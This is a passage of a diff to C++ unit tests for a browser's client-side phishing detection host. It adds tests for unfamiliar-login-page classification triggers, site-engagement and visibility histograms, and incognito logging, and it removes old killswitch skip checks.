       .WillRepeatedly(Return(true));
 
   // Common expectations.
-  EXPECT_CALL(*csd_service_, IsLocalResource(_)).WillRepeatedly(Return(false));
   EXPECT_CALL(*csd_service_, IsPrivateIPAddress(_))
       .WillRepeatedly(Return(false));
   EXPECT_CALL(*database_manager_.get(), CanCheckUrl(_))
@@ -854,18 +1109,102 @@ TEST_F(ClientSideDetectionHostTest, UserReportSkipsReportLimit) {
 
   // Now trigger USER_REPORT. It should skip report limit and start
   // classification.
-  csd_host_->ReportUnsafeSite(SkBitmap());
+  base::test::TestFuture<void> future;
+  csd_host_->ReportUnsafeSite(SkBitmap(), future.GetCallback());
 
   base::RunLoop().RunUntilIdle();
+
+  EXPECT_TRUE(future.IsReady());
 
   fake_phishing_detector_.CheckMessage(&url);
 }
 
-TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneMultiplePings) {
+#if BUILDFLAG(IS_LINUX) && defined(THREAD_SANITIZER)
+// TODO(crbug.com/542592773): Flaky on Linux TSan.
+#define MAYBE_UnfamiliarLoginPageTriggersClassification \
+  DISABLED_UnfamiliarLoginPageTriggersClassification
+#else
+#define MAYBE_UnfamiliarLoginPageTriggersClassification \
+  UnfamiliarLoginPageTriggersClassification
+#endif
+
+TEST_F(ClientSideDetectionHostTest,
+       MAYBE_UnfamiliarLoginPageTriggersClassification) {
   if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
     GTEST_SKIP();
   }
 
+  base::test::ScopedFeatureList feature_list;
+  feature_list.InitAndEnableFeature(kProactivePasswordProtection);
+
+  safe_browsing::SetSafeBrowsingState(
+      profile()->GetPrefs(),
+      safe_browsing::SafeBrowsingState::ENHANCED_PROTECTION);
+
+  GURL url("http://example.com/");
+
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
+
+  NavigateAndCommit(url);
+  WaitAndCheckPreClassificationChecks();
+
+  fake_phishing_detector_.Reset();
+
+  // Trigger UNFAMILIAR_LOGIN_PAGE.
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, &kFalse);
+  csd_host_->OnUnfamiliarLoginPageDetected();
+  WaitAndCheckPreClassificationChecks();
+
+  fake_phishing_detector_.CheckMessage(&url);
+  EXPECT_EQ(safe_browsing::mojom::ClientSideDetectionType::kUnfamiliarLoginPage,
+            fake_phishing_detector_.last_request_type());
+}
+
+// TODO(crbug.com/542592773): Flaky on Linux TSAN.
+#if BUILDFLAG(IS_LINUX) && defined(THREAD_SANITIZER)
+#define MAYBE_UnfamiliarLoginPage_NoEnhancedProtection_NoTrigger \
+  DISABLED_UnfamiliarLoginPage_NoEnhancedProtection_NoTrigger
+#else
+#define MAYBE_UnfamiliarLoginPage_NoEnhancedProtection_NoTrigger \
+  UnfamiliarLoginPage_NoEnhancedProtection_NoTrigger
+#endif
+TEST_F(ClientSideDetectionHostTest,
+       MAYBE_UnfamiliarLoginPage_NoEnhancedProtection_NoTrigger) {
+  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
+    GTEST_SKIP();
+  }
+
+  base::test::ScopedFeatureList feature_list;
+  feature_list.InitWithFeatures(
+      /*enabled_features=*/{kProactivePasswordProtection},
+      /*disabled_features=*/{kClientSideDetectionOnlyESBClassification});
+
+  // Disable Enhanced Protection.
+  safe_browsing::SetSafeBrowsingState(
+      profile()->GetPrefs(),
+      safe_browsing::SafeBrowsingState::STANDARD_PROTECTION);
+
+  GURL url("http://example.com/");
+
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
+
+  NavigateAndCommit(url);
+  WaitAndCheckPreClassificationChecks();
+
+  fake_phishing_detector_.Reset();
+
+  // Trigger UNFAMILIAR_LOGIN_PAGE.
+  csd_host_->OnUnfamiliarLoginPageDetected();
+
+  base::RunLoop().RunUntilIdle();
+
+  // Should NOT trigger.
+  EXPECT_FALSE(fake_phishing_detector_.phishing_detection_started());
+}
+
+TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneMultiplePings) {
   // Case 3 & 4: client thinks a page is phishing then navigates to
   // another page which is also considered phishing by the client
   // before the server responds with a verdict.  After a while the
@@ -889,7 +1228,7 @@ TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneMultiplePings) {
   GURL other_phishing_url("http://other_phishing_url.com/bla");
   database_manager_->SetAllowlistLookupDetailsForUrl(other_phishing_url, false);
   ExpectPreClassificationChecks(other_phishing_url, &kFalse, &kFalse, &kFalse,
-                                &kFalse, &kFalse);
+                                &kFalse);
   // We navigate away.  The callback cb should be revoked.
   NavigateAndCommit(other_phishing_url);
   // Wait for the pre-classification checks to finish for other_phishing_url.
@@ -941,10 +1280,6 @@ TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneMultiplePings) {
 }
 
 TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneVerdictNotPhishing) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   // Case 5: renderer sends a verdict string that isn't phishing.
   ClientPhishingRequest verdict;
   verdict.set_url("http://not-phishing.com/");
@@ -959,10 +1294,6 @@ TEST_F(ClientSideDetectionHostTest, PhishingDetectionDoneVerdictNotPhishing) {
 TEST_F(
     ClientSideDetectionHostTest,
     PhishingDetectionDoneServerModelPhishyAndExistsInHighConfidenceAllowlist) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   base::HistogramTester histogram_tester;
 
   // Client thinks the page is phishing and so does the server.
@@ -1011,19 +1342,94 @@ TEST_F(
 }
 
 TEST_F(ClientSideDetectionHostTest,
-       PhishingDetectionDoneVerdictNotPhishingButSBMatchOnNewRVH) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
+       PhishingDetectionDoneUnfamiliarLoginPageSiteEngagementScore) {
+  base::HistogramTester histogram_tester;
 
+  ClientSideDetectionService::ClientReportPhishingRequestCallback cb;
+  GURL phishing_url("http://unfamiliarloginpage.com/");
+  ClientPhishingRequest verdict;
+  verdict.set_url(phishing_url.spec());
+  verdict.set_client_score(1.0f);
+  verdict.set_is_phishing(true);
+
+  site_engagement::SiteEngagementService::Get(profile())->ResetBaseScoreForURL(
+      phishing_url, 42.0);
+
+  EXPECT_CALL(*csd_service_, SendClientReportPhishingRequest(
+                                 PartiallyEqualVerdict(verdict), _, _))
+      .WillOnce(MoveArg<1>(&cb));
+  PhishingDetectionDone(mojo_base::ProtoWrapper(verdict),
+                        ClientSideDetectionType::UNFAMILIAR_LOGIN_PAGE);
+  EXPECT_TRUE(Mock::VerifyAndClear(csd_host_.get()));
+  EXPECT_TRUE(Mock::VerifyAndClear(csd_service_.get()));
+  ASSERT_FALSE(cb.is_null());
+
+  // Simulate server response: not phishing (false).
+  std::move(cb).Run(phishing_url, /*is_phishing=*/false, net::HTTP_OK,
+                    std::nullopt);
+
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.ServerModelDetectsPhishing", false, 1);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.ServerModelDetectsPhishing.UnfamiliarLoginPage", false,
+      1);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.UnfamiliarLoginPage.SiteEngagementScore.NotPhishing",
+      42, 1);
+  histogram_tester.ExpectTotalCount(
+      "SBClientPhishing.UnfamiliarLoginPage.SiteEngagementScore.Phishing", 0);
+}
+
+TEST_F(ClientSideDetectionHostIncognitoTest,
+       PhishingDetectionDoneUnfamiliarLoginPageOffTheRecordDoesNotLog) {
+  base::HistogramTester histogram_tester;
+
+  ClientSideDetectionService::ClientReportPhishingRequestCallback cb;
+  GURL phishing_url("http://unfamiliarloginpage.com/");
+  ClientPhishingRequest verdict;
+  verdict.set_url(phishing_url.spec());
+  verdict.set_client_score(1.0f);
+  verdict.set_is_phishing(true);
+
+  site_engagement::SiteEngagementService::Get(profile())->ResetBaseScoreForURL(
+      phishing_url, 42.0);
+
+  EXPECT_EQ(csd_host_->GetSiteEngagementScore(phishing_url), std::nullopt);
+
+  EXPECT_CALL(*csd_service_, SendClientReportPhishingRequest(
+                                 PartiallyEqualVerdict(verdict), _, _))
+      .WillOnce(MoveArg<1>(&cb));
+  PhishingDetectionDone(mojo_base::ProtoWrapper(verdict),
+                        ClientSideDetectionType::UNFAMILIAR_LOGIN_PAGE);
+  EXPECT_TRUE(Mock::VerifyAndClear(csd_host_.get()));
+  EXPECT_TRUE(Mock::VerifyAndClear(csd_service_.get()));
+  ASSERT_FALSE(cb.is_null());
+
+  // Simulate server response: not phishing (false).
+  std::move(cb).Run(phishing_url, /*is_phishing=*/false, net::HTTP_OK,
+                    std::nullopt);
+
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.ServerModelDetectsPhishing", false, 1);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.ServerModelDetectsPhishing.UnfamiliarLoginPage", false,
+      1);
+  histogram_tester.ExpectTotalCount(
+      "SBClientPhishing.UnfamiliarLoginPage.SiteEngagementScore.NotPhishing",
+      0);
+  histogram_tester.ExpectTotalCount(
+      "SBClientPhishing.UnfamiliarLoginPage.SiteEngagementScore.Phishing", 0);
+}
+
+TEST_F(ClientSideDetectionHostTest,
+       PhishingDetectionDoneVerdictNotPhishingButSBMatchOnNewRVH) {
   // When navigating to a different host (thus creating a pending RVH) which
   // matches regular malware list, and after navigation the renderer sends a
   // verdict string that isn't phishing, we should still send the report.
 
   GURL start_url("http://safe.example.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(start_url, false);
-  ExpectPreClassificationChecks(start_url, &kFalse, &kFalse, &kFalse, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(start_url, &kFalse, &kFalse, &kFalse, &kFalse);
   NavigateAndCommit(start_url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1036,8 +1442,7 @@ TEST_F(ClientSideDetectionHostTest,
   verdict.set_is_phishing(false);
 
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1046,10 +1451,6 @@ TEST_F(ClientSideDetectionHostTest,
 
 TEST_F(ClientSideDetectionHostTest,
        PhishingDetectionDoneEnhancedProtectionShouldHaveToken) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
   ClientPhishingRequest verdict;
@@ -1078,10 +1479,6 @@ TEST_F(ClientSideDetectionHostTest,
 
 TEST_F(ClientSideDetectionHostTest,
        PhishingDetectionDoneCalledTwiceShouldSucceed) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
   ClientPhishingRequest verdict;
@@ -1128,10 +1525,6 @@ TEST_F(ClientSideDetectionHostTest,
 
 TEST_F(ClientSideDetectionHostIncognitoTest,
        PhishingDetectionDoneIncognitoShouldNotHaveToken) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
   ClientPhishingRequest verdict;
@@ -1153,10 +1546,6 @@ TEST_F(ClientSideDetectionHostIncognitoTest,
 
 TEST_F(ClientSideDetectionHostTest,
        PhishingDetectionDoneNoEnhancedProtectionShouldNotHaveToken) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   ClientPhishingRequest verdict;
   verdict.set_url("http://example.com/");
   verdict.set_client_score(1.0f);
@@ -1174,51 +1563,76 @@ TEST_F(ClientSideDetectionHostTest,
   PhishingDetectionDone(mojo_base::ProtoWrapper(verdict));
 }
 
-// This test doesn't work because it makes assumption about how
-// the message loop is run, and those assumptions are wrong when properly
-// simulating a navigation with browser-side navigations.
-// TODO(clamy): Fix the test and re-enable. See crbug.com/41338215.
-TEST_F(ClientSideDetectionHostTest,
-       DISABLED_NavigationCancelsShouldClassifyUrl) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
+// Verifies that canceling pending pre-classification requests works as expected
+// when a new navigation commits before the first URL's checks finish. Ensures
+// that the canceled request logs `NO_CLASSIFY_CANCEL` and the new navigation
+// completes classification with `CLASSIFY`.
+TEST_F(ClientSideDetectionHostTest, NavigationCancelsShouldClassifyUrl) {
+  base::HistogramTester histogram_tester;
 
   // Test that canceling pending should classify requests works as expected.
   GURL first_url("http://first.phishy.url.com");
   GURL second_url("http://second.url.com/");
-  // The first few checks are done synchronously so check that they have been
-  // done for the first URL, while the second URL has all the checks done.  We
-  // need to manually set up the IsPrivateIPAddress mock since if the same mock
-  // expectation is specified twice, gmock will only use the last instance of
-  // it, meaning the first will never be matched.
+
+  // Set allowlist details for both URLs so neither triggers an assertion
+  // failure in the mock database manager.
+  database_manager_->SetAllowlistLookupDetailsForUrl(first_url, false);
+  database_manager_->SetAllowlistLookupDetailsForUrl(second_url, false);
+
+  // Both navigations perform the private IP check.
   EXPECT_CALL(*csd_service_, IsPrivateIPAddress(_))
       .WillOnce(Return(false))
       .WillOnce(Return(false));
-  ExpectPreClassificationChecks(first_url, nullptr, &kFalse, nullptr, nullptr,
-                                nullptr);
-  ExpectPreClassificationChecks(second_url, nullptr, &kFalse, &kFalse, &kFalse,
-                                nullptr);
+
+  // The first URL starts pre-classification and checks the CSD allowlist
+  // before being canceled by the second navigation.
+  ExpectPreClassificationChecks(first_url, nullptr, &kFalse, nullptr, nullptr);
+  // The second URL completes all pre-classification checks.
+  ExpectPreClassificationChecks(second_url, nullptr, &kFalse, &kFalse, &kFalse);
+
+  // Wait specifically for the second URL to finish pre-classification with
+  // `CLASSIFY`. The canceled `first_url` logs `NO_CLASSIFY_CANCEL`, which would
+  // otherwise prematurely quit the default observer in
+  // `ExpectPreClassificationChecks`.
+  base::RunLoop run_loop;
+  base::StatisticsRecorder::ScopedHistogramSampleObserver observer(
+      "SBClientPhishing.PreClassificationCheckResult",
+      base::BindRepeating(
+          [](base::RepeatingClosure quit_closure,
+             std::string_view /*histogram_name*/, uint64_t /*name_hash*/,
+             base::HistogramBase::Sample32 sample) {
+            if (sample == PreClassificationCheckResult::CLASSIFY) {
+              quit_closure.Run();
+            }
+          },
+          run_loop.QuitClosure()));
 
   NavigateAndCommit(first_url);
   // Don't flush the message loop, as we want to navigate to a different
   // url before the final pre-classification checks are run.
   NavigateAndCommit(second_url);
-  WaitAndCheckPreClassificationChecks();
+
+  run_loop.Run();
+
+  FlushPhishingDetectorForTesting();
+
+  fake_phishing_detector_.CheckMessage(&second_url);
+
+  histogram_tester.ExpectBucketCount(
+      "SBClientPhishing.PreClassificationCheckResult",
+      PreClassificationCheckResult::NO_CLASSIFY_CANCEL, 1);
+  histogram_tester.ExpectBucketCount(
+      "SBClientPhishing.PreClassificationCheckResult",
+      PreClassificationCheckResult::CLASSIFY, 1);
 }
 
 TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckPass) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   base::HistogramTester histogram_tester;
 
   // Navigate the tab to a page.  We should see a StartPhishingDetection IPC.
   GURL url("http://host.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1231,26 +1645,18 @@ TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckPass) {
       "SBClientPhishing.PreClassificationCheckResult.TriggerModel",
       PreClassificationCheckResult::CLASSIFY, 1);
   histogram_tester.ExpectBucketCount(
-      "SBClientPhishing.OnDeviceModelSessionAliveOnNewPreclassification", false,
-      1);
-  histogram_tester.ExpectBucketCount(
       "SBClientPhishing.IntelligentScanOngoingOnNewPreclassification", false,
       1);
 }
 
 TEST_F(ClientSideDetectionHostTest,
        TestPreClassificationCheckPassAlternateObserverOrder) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   base::HistogramTester histogram_tester;
 
   // Navigate the tab to a page.  We should see a StartPhishingDetection IPC.
   GURL url("http://host.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
 
   NavigateAndCommit(url, /*reverse_callback_order=*/true);
 
@@ -1265,40 +1671,111 @@ TEST_F(ClientSideDetectionHostTest,
       "SBClientPhishing.PreClassificationCheckResult.TriggerModel",
       PreClassificationCheckResult::CLASSIFY, 1);
   histogram_tester.ExpectBucketCount(
-      "SBClientPhishing.OnDeviceModelSessionAliveOnNewPreclassification", false,
-      1);
-  histogram_tester.ExpectBucketCount(
       "SBClientPhishing.IntelligentScanOngoingOnNewPreclassification", false,
       1);
 }
 
+// Tests that high confidence allowlist checking is skipped when CSD allowlist
+// matches, and no classification takes place.
 TEST_F(ClientSideDetectionHostTest,
        TestPreClassificationCheckMatchCSDAllowlist) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
+  base::HistogramTester histogram_tester;
   GURL url("http://host.com/");
-  database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, &kTrue, nullptr, nullptr,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, &kTrue, nullptr, nullptr);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
+
+  EXPECT_EQ(database_manager_->hc_check_count(), 0);
+  histogram_tester.ExpectTotalCount(
+      "SBClientPhishing.HighConfidenceAllowlistCheckDuration", 0);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.MatchHighConfidenceAllowlist",
+      ClientSideAllowlistMatchResult::kCsdMatch, 1);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.MatchHighConfidenceAllowlist.TriggerModel",
+      ClientSideAllowlistMatchResult::kCsdMatch, 1);
+  histogram_tester.ExpectBucketCount(
+      "SBClientPhishing.PreClassificationCheckResult",
+      PreClassificationCheckResult::NO_CLASSIFY_MATCH_CSD_ALLOWLIST, 1);
+  histogram_tester.ExpectBucketCount(
+      "SBClientPhishing.PreClassificationCheckResult.TriggerModel",
+      PreClassificationCheckResult::NO_CLASSIFY_MATCH_CSD_ALLOWLIST, 1);
+}
+
+// Tests that high confidence allowlist checking is skipped when CSD allowlist
+// matches even if a sample ping is triggered.
+TEST_F(ClientSideDetectionHostTest,
+       TestPreClassificationCheckMatchCSDAllowlistWithSamplePing) {
+  SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
+  csd_host_->set_sample_ping_rate_for_testing(1.0f);
+  base::HistogramTester histogram_tester;
+
+  GURL url("http://host.com/");
+  ExpectPreClassificationChecks(url, &kFalse, &kTrue, &kFalse, &kFalse);
+  NavigateAndCommit(url);
+  WaitAndCheckPreClassificationChecks();
+
+  fake_phishing_detector_.CheckMessage(&url);
+
+  EXPECT_EQ(database_manager_->hc_check_count(), 0);
+  histogram_tester.ExpectTotalCount(
+      "SBClientPhishing.HighConfidenceAllowlistCheckDuration", 0);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.MatchHighConfidenceAllowlist",
+      ClientSideAllowlistMatchResult::kCsdMatch, 1);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.MatchHighConfidenceAllowlist.TriggerModel",
+      ClientSideAllowlistMatchResult::kCsdMatch, 1);
+  histogram_tester.ExpectBucketCount(
+      "SBClientPhishing.PreClassificationCheckResult",
+      PreClassificationCheckResult::CLASSIFY, 1);
+  histogram_tester.ExpectBucketCount(
+      "SBClientPhishing.PreClassificationCheckResult.TriggerModel",
+      PreClassificationCheckResult::CLASSIFY, 1);
+}
+
+// Tests that high confidence allowlist checking is skipped even when a sample
+// ping is triggered, and that an HC allowlist match no longer suppresses a
+// sampled CSD-allowlisted ping (classification proceeds).
+TEST_F(ClientSideDetectionHostTest,
+       TestPreClassificationCheckMatchCSDAllowlistWithSamplePingAndMatchHC) {
+  SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
+  csd_host_->set_sample_ping_rate_for_testing(1.0f);
+  SetHighConfidenceAllowlistAcceptanceRate(1.0f);
+  base::HistogramTester histogram_tester;
+
+  GURL url("http://host.com/");
+  ExpectPreClassificationChecks(url, &kFalse, &kTrue, &kFalse, &kFalse);
+  NavigateAndCommit(url);
+  WaitAndCheckPreClassificationChecks();
+
+  fake_phishing_detector_.CheckMessage(&url);
+
+  EXPECT_EQ(database_manager_->hc_check_count(), 0);
+  histogram_tester.ExpectTotalCount(
+      "SBClientPhishing.HighConfidenceAllowlistCheckDuration", 0);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.MatchHighConfidenceAllowlist",
+      ClientSideAllowlistMatchResult::kCsdMatch, 1);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.MatchHighConfidenceAllowlist.TriggerModel",
+      ClientSideAllowlistMatchResult::kCsdMatch, 1);
+  histogram_tester.ExpectBucketCount(
+      "SBClientPhishing.PreClassificationCheckResult",
+      PreClassificationCheckResult::CLASSIFY, 1);
+  histogram_tester.ExpectBucketCount(
+      "SBClientPhishing.PreClassificationCheckResult.TriggerModel",
+      PreClassificationCheckResult::CLASSIFY, 1);
 }
 
 TEST_F(ClientSideDetectionHostTest,
        TestPreClassificationCheckMatchHighConfidenceAllowlist) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  csd_host_->set_high_confidence_allowlist_acceptance_rate_for_testing(1.0f);
+  SetHighConfidenceAllowlistAcceptanceRate(1.0f);
   base::HistogramTester histogram_tester;
 
   GURL url("http://host.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/true);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1311,17 +1788,12 @@ TEST_F(ClientSideDetectionHostTest,
 
 TEST_F(ClientSideDetectionHostTest,
        TestPreClassificationCheckDoesNotMatchHighConfidenceAllowlist) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  csd_host_->set_high_confidence_allowlist_acceptance_rate_for_testing(0.0f);
+  SetHighConfidenceAllowlistAcceptanceRate(0.0f);
   base::HistogramTester histogram_tester;
 
   GURL url("http://host.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/true);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1333,10 +1805,6 @@ TEST_F(ClientSideDetectionHostTest,
 }
 
 TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckXHTML) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   // Check that XHTML is supported, in addition to the default HTML type.
   GURL url("http://host.com/xhtml");
   auto navigation =
@@ -1346,8 +1814,7 @@ TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckXHTML) {
 
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
 
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
   navigation->Commit();
   if (base::FeatureList::IsEnabled(kClientSideDetectionNewObservers)) {
     NotifyClientSideDetectionObservers();
@@ -1358,15 +1825,10 @@ TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckXHTML) {
 }
 
 TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckTwoNavigations) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   // Navigate to two hosts, which should cause two IPCs.
   GURL url1("http://host1.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url1, false);
-  ExpectPreClassificationChecks(url1, &kFalse, &kFalse, &kFalse, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(url1, &kFalse, &kFalse, &kFalse, &kFalse);
   NavigateAndCommit(url1);
   WaitAndCheckPreClassificationChecks();
 
@@ -1374,27 +1836,114 @@ TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckTwoNavigations) {
 
   GURL url2("http://host2.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url2, false);
-  ExpectPreClassificationChecks(url2, &kFalse, &kFalse, &kFalse, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(url2, &kFalse, &kFalse, &kFalse, &kFalse);
   NavigateAndCommit(url2);
   WaitAndCheckPreClassificationChecks();
 
   fake_phishing_detector_.CheckMessage(&url2);
 }
 
-TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckCancelActor) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
+TEST_F(ClientSideDetectionHostTest, RecordsSurfaceAvailabilityAtDispatch) {
   base::HistogramTester histogram_tester;
+  GURL url("http://host.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
+  NavigateAndCommit(url);
+  WaitAndCheckPreClassificationChecks();
+  fake_phishing_detector_.CheckMessage(&url);
+
+  // The test RenderWidgetHostView never has a compositing surface to copy.
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.SurfaceAvailableForCopy", false, 1);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.SurfaceAvailableForCopy.TriggerModel", false, 1);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.VisibilityAtClassification",
+      ClientSideDetectionHost::ClassificationVisibility::kVisible, 1);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.VisibilityAtClassification.TriggerModel",
+      ClientSideDetectionHost::ClassificationVisibility::kVisible, 1);
+}
+
+TEST_F(ClientSideDetectionHostTest,
+       RecordsHiddenVisibilityAtDispatchForBackgroundTab) {
+  base::HistogramTester histogram_tester;
+  web_contents()->WasHidden();
+  ASSERT_EQ(web_contents()->GetVisibility(), content::Visibility::HIDDEN);
+
+  GURL url("http://host.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
+  NavigateAndCommit(url);
+  WaitAndCheckPreClassificationChecks();
+  fake_phishing_detector_.CheckMessage(&url);
+
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.VisibilityAtClassification",
+      ClientSideDetectionHost::ClassificationVisibility::kHidden, 1);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.VisibilityAtClassification.TriggerModel",
+      ClientSideDetectionHost::ClassificationVisibility::kHidden, 1);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.SurfaceAvailableForCopy", false, 1);
+
+  web_contents()->WasOccluded();
+  ASSERT_EQ(web_contents()->GetVisibility(), content::Visibility::OCCLUDED);
+
+  GURL occluded_url("http://other.host.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(occluded_url, false);
+  ExpectPreClassificationChecks(occluded_url, &kFalse, &kFalse, &kFalse,
+                                &kFalse);
+  NavigateAndCommit(occluded_url);
+  WaitAndCheckPreClassificationChecks();
+  fake_phishing_detector_.CheckMessage(&occluded_url);
+
+  histogram_tester.ExpectBucketCount(
+      "SBClientPhishing.VisibilityAtClassification",
+      ClientSideDetectionHost::ClassificationVisibility::kOccluded, 1);
+  histogram_tester.ExpectBucketCount(
+      "SBClientPhishing.VisibilityAtClassification.TriggerModel",
+      ClientSideDetectionHost::ClassificationVisibility::kOccluded, 1);
+}
+
+TEST_F(ClientSideDetectionHostTest,
+       DoesNotRecordSurfaceAvailabilityWhenPreClassificationFails) {
+  base::HistogramTester histogram_tester;
+  GURL url("http://host.com/");
+  // Matching the CSD allowlist stops the request before dispatch.
+  ExpectPreClassificationChecks(url, &kFalse, &kTrue, nullptr, nullptr);
+  NavigateAndCommit(url);
+  WaitAndCheckPreClassificationChecks();
+  fake_phishing_detector_.CheckMessage(nullptr);
+
+  histogram_tester.ExpectTotalCount("SBClientPhishing.SurfaceAvailableForCopy",
+                                    0);
+  histogram_tester.ExpectTotalCount(
+      "SBClientPhishing.VisibilityAtClassification", 0);
+}
+
+TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckCancelActor) {
+  base::HistogramTester histogram_tester;
+
